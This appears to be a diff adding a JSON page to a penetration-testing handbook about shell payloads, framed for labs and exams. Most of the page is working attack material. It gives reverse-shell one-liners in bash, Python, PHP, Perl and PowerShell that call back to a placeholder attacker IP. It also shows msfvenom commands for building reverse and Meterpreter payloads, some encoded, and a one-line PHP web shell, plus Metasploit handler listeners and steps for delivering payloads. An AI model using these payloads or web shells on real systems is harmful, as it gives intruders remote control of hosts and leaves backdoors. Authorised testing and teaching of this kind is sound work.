@@ -1,0 +1,427 @@
+{
+ "slug": "shell-payloads",
+ "title": "Payloads & Web Shells — Bind, Reverse, msfvenom",
+ "navTitle": "",
+ "icon": "🧨",
+ "sector": "exploitation",
+ "group": "exploitation",
+ "groupLabel": "Exploitation & Payloads",
+ "kind": "workflow",
+ "order": 15,
+ "reviewed": "2026-12-06",
+ "tags": [
+  "payloads"
+ ],
+ "description": "a shell is a payload plus a listener. The payload decides where the connection starts (bind or reverse) and what wraps it (raw shell, Meterpreter, web shell). Get the direction right for the target's firewall, choose the smallest format the host can execute, and catch it on a port you actually control. Stabilising the result and moving files are on the shells and file-transfer pages; this page is the payload side.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "shell-payloads-choose-and-build",
+   "title": "Choose and build",
+   "rawTitle": "Choose and build",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "shell-payloads-01",
+     "n": "01",
+     "title": "Decide bind or reverse",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "Reverse  target -> attacker    works through NAT and most egress rules\nBind     attacker -> target    needs an open inbound port on the target"
+      },
+      {
+       "lang": "bash",
+       "code": "nc -zv <TARGET_IP> <TARGET_PORT>\nnmap -sT -p <TARGET_PORT> <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "whether the target can reach you at all. Reverse shells need outbound TCP from the target; bind shells need an inbound port the firewall already allows.",
+      "decision": "egress is open (the usual exam and lab case) → reverse payload. No egress but an allowed inbound port → bind payload. Neither → web shell or command execution inside an existing service.",
+      "next": "Step 02 or Step 03.",
+      "mistake": "choosing a bind shell on a host behind NAT. The port opens on the target and nobody can reach it.",
+      "evidence": "the egress test or the listening port, and the direction you chose."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "payloads",
+     "tags": [
+      "payloads"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shell-payloads-02",
+     "n": "02",
+     "title": "Use a language one-liner when you have no payload",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# listener first, on Kali\nnc -lvnp <LOCAL_PORT>\n\n# then, on the target: pick the interpreter that exists\nbash -i >& /dev/tcp/<ATTACKER_IP>/<LOCAL_PORT> 0>&1\npython3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"<ATTACKER_IP>\",<LOCAL_PORT>));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call([\"/bin/sh\",\"-i\"])'\nphp -r '$s=fsockopen(\"<ATTACKER_IP>\",<LOCAL_PORT>);exec(\"/bin/sh -i <&3 >&3 2>&3\");'\nperl -e 'use Socket;$i=\"<ATTACKER_IP>\";$p=<LOCAL_PORT>;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");'"
+      },
+      {
+       "lang": "powershell",
+       "code": "$c=New-Object Net.Sockets.TCPClient(\"<ATTACKER_IP>\",<LOCAL_PORT>);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$sb=([text.encoding]::ASCII).GetBytes($r+\"PS \"+(pwd).Path+\"> \");$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a prompt arriving on the listener. A one-liner needs no upload and no compiler, which is why it is the first thing to try.",
+      "decision": "a shell lands → stabilise it (shells page) and continue. Nothing arrives → the interpreter is missing or outbound is filtered; move to a compiled payload (Step 03).",
+      "next": "Step 03 if the one-liner fails, otherwise the shells page.",
+      "mistake": "assuming `bash` exists on the target. BusyBox, `sh` and PowerShell hosts need a different line.",
+      "evidence": "the interpreter used, the exact one-liner, and the listener output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "payloads",
+     "tags": [
+      "payloads"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shell-payloads-03",
+     "n": "03",
+     "title": "Build a payload with msfvenom",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "msfvenom -l payloads | grep -E \"shell_reverse|meterpreter\" | head\nmsfvenom -p linux/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f elf -o <BINARY>\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f exe -o <BINARY>\nmsfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f exe -o <BINARY>\nmsfvenom -p php/reverse_php LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f raw -o <FILE>\nmsfvenom -p java/jsp_shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f war -o <FILE>\nmsfvenom -p linux/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f elf -e x64/xor_dynamic -i 3 -o <BINARY>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a file with the right format for the target — `elf` for Linux, `exe` for Windows, `war` for Tomcat, `raw` PHP for a web root. `shell/reverse_tcp` is the staged form; `shell_reverse_tcp` is stageless and survives a listener that cannot serve a second stage.",
+      "decision": "the payload runs → Step 05. It is deleted or blocked → rebuild stageless, drop the encoder (it is not an AV bypass), or fall back to a one-liner.",
+      "next": "Step 05.",
+      "mistake": "matching the wrong architecture or using a staged payload behind a listener that only accepts one connection. `file <BINARY>` before you upload.",
+      "evidence": "the exact `msfvenom` command, the payload name, and the SHA-256 of the artefact."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "payloads",
+     "tags": [
+      "payloads"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shell-payloads-04",
+     "n": "04",
+     "title": "Drop a web shell when you have file write",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ls /usr/share/webshells/php /usr/share/webshells/aspx\ncp /usr/share/laudanum/php/php-reverse-shell.php <FILE>\ncp /usr/share/webshells/aspx/cmdasp.aspx <FILE>"
+      },
+      {
+       "lang": "php",
+       "code": "<?php system($_GET[\"cmd\"]); ?>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "a write primitive in a directory the web server executes, or an upload feature that lets you place the file. PHP, ASPX, JSP and CFM shells are in `/usr/share/webshells` and `/usr/share/laudanum`.",
+      "lookFor": "a request that returns command output, or a callback when you trigger the reverse shell. A web shell lives inside the web server's user, so its privilege is the service account.",
+      "decision": "command output returns → use it to fetch a full payload or read files. Uploaded but not executed → check the extension handler, the upload directory and the file permissions.",
+      "next": "Step 05 to catch a reverse shell, or the shells page to stabilise.",
+      "mistake": "uploading a `.php` shell to a server that only executes `.php5` or where uploads are stored outside the web root. Confirm the handler first.",
+      "evidence": "the shell path, the URL and parameter that trigger it, and the returned output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "payloads",
+     "tags": [
+      "payloads"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shell-payloads-catch-and-deliver",
+   "title": "Catch and deliver",
+   "rawTitle": "Catch and deliver",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "shell-payloads-05",
+     "n": "05",
+     "title": "Start the right listener",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nc -lvnp <LOCAL_PORT>\nrlwrap nc -lvnp <LOCAL_PORT>\nsocat TCP-LISTEN:<LOCAL_PORT>,reuseaddr,fork -"
+      },
+      {
+       "lang": "bash",
+       "code": "msfconsole -q -x \"use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST <ATTACKER_IP>; set LPORT <LOCAL_PORT>; run\"\nmsfconsole -q -x \"use exploit/multi/handler; set PAYLOAD linux/x64/shell_reverse_tcp; set LHOST <ATTACKER_IP>; set LPORT <LOCAL_PORT>; run\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the connection arriving on the port you set in the payload, with the matching payload handler. A staged payload needs `multi/handler`, not plain `nc`.",
+      "decision": "a shell or Meterpreter session appears → Step 06. Nothing connects → the listener is on the wrong interface or port, or the payload's `LHOST` is wrong.",
+      "next": "Step 06.",
+      "mistake": "binding the listener to `127.0.0.1`. Use `-l` (all interfaces) or the VPN address, and open the port on the host firewall.",
+      "evidence": "the listener command, its bind address and port, and the session that arrived."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "payloads",
+     "tags": [
+      "payloads"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shell-payloads-06",
+     "n": "06",
+     "title": "Deliver, trigger and confirm",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "file <BINARY>\nsha256sum <BINARY>\n# serve it, then trigger it once it is on the target\npython3 -m http.server <LOCAL_PORT>"
+      },
+      {
+       "lang": "text",
+       "code": "Windows:  C:\\Windows\\Temp\\<BINARY>.exe\nLinux:    /tmp/<BINARY> && chmod +x /tmp/<BINARY>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the file executing and the callback arriving, and a `whoami`/`hostname` that proves which context you landed in. Confirm the hash on both sides before you run it.",
+      "decision": "the callback is the expected user → continue with enumeration. It is SYSTEM or root → record it and move to post-exploitation carefully. No callback → re-check the delivery path (file-transfer page) and the listener.",
+      "next": "the shells page for a TTY, then enumeration.",
+      "mistake": "running a payload from a directory the account cannot execute, or over a `noexec` mount. Prefer `C:\\Windows\\Temp`, `/tmp` and `/dev/shm`.",
+      "evidence": "the file hash, the delivery command, the execution command, and the identity of the shell."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "payloads",
+     "tags": [
+      "payloads"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shell-payloads-07",
+     "n": "07",
+     "title": "Remove the artefacts and record the chain",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# on the target\nrm -f <BINARY> <FILE>\n# on Kali: stop listeners and handlers\njobs -l\nkill %1 2>/dev/null"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "removed payloads and web shells, closed listeners, and a note of the payload, format, port and handler.",
+      "decision": "the engagement continues → keep the payload recipe, not the binary. Finished → remove web shells from the web root and close every handler.",
+      "next": "reporting.",
+      "mistake": "leaving a web shell in a client's web root. It is an unauthenticated backdoor and a finding in its own right.",
+      "evidence": "the cleanup commands, the payload recipe, and the hash of anything retained for the report."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "payloads",
+     "tags": [
+      "payloads"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shell-payloads-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "Target can reach Kali",
+       "Reverse payload (Step 01)",
+       "Open a bind port"
+      ],
+      [
+       "No egress, inbound port allowed",
+       "Bind payload (Step 01)",
+       "Retry the reverse shell"
+      ],
+      [
+       "Interpreter present",
+       "One-liner first (Step 02)",
+       "Upload a binary"
+      ],
+      [
+       "Need Meterpreter",
+       "Staged payload + `multi/handler` (Steps 03/05)",
+       "Catch it with `nc`"
+      ],
+      [
+       "Upload directory executes PHP",
+       "Web shell (Step 04)",
+       "Upload an `.exe` there"
+      ],
+      [
+       "Payload blocked",
+       "Stageless rebuild (Step 03)",
+       "Add more encoders blindly"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shell-payloads-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "Listener gets nothing",
+       "Wrong `LHOST`/`LPORT` in the payload",
+       "Rebuild with the VPN address"
+      ],
+      [
+       "Connection refused on listener",
+       "Port already in use",
+       "`ss -tulnp` and pick another"
+      ],
+      [
+       "Session dies immediately",
+       "Staged payload, wrong handler",
+       "Use `multi/handler` with the same payload"
+      ],
+      [
+       "Web shell shows source",
+       "PHP not executed",
+       "Check the handler and extension"
+      ],
+      [
+       "`Permission denied` on Linux",
+       "No execute bit or `noexec`",
+       "`chmod +x`, move to `/dev/shm`"
+      ],
+      [
+       "Payload deleted by AV",
+       "Signature match",
+       "Stageless rebuild, or a one-liner instead"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shell-payloads-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The payload type, format, `LHOST`/`LPORT`, and hash.",
+      "The listener command and the port it bound.",
+      "The delivery and execution commands, and where the file landed.",
+      "The identity of the resulting shell (`whoami`, `hostname`).",
+      "Cleanup commands and anything retained."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shell-payloads-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`msfvenom -h`, `msfvenom -l payloads`, `nc -h`, `socat -h`.",
+      "Metasploit payloads:",
+      "Reverse shell generator:",
+      "PayloadsAllTheThings:",
+      "Webshells:",
+      "Laudanum:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shell-payloads-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `msfvenom`, `msfconsole`, `nc`, `ncat`, `socat`, `rlwrap`, `python3`, `php` and `file`. The Windows PowerShell one-liner and the ASPX shell are target-side and were not executed here. No payload was delivered, so every step is **Documented**. Architectures, interpreters, upload paths and AV behaviour are environment dependent; Steps 04 and 06 are **Advanced** because they place and run code on the target."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 7,
+ "commandCount": 12
+}
